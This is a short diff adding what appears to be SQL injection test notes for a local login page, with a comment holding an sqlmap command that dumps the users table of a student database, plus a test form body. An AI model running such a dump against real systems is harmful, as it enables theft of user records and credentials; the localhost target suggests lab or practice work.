@@ -1,0 +1,3 @@
+http://localhost:8088/login (POST)  # /usr/bin/sqlmap -r request.txt -D studentdb -T users --dump --batch
+
+username=test&password=test
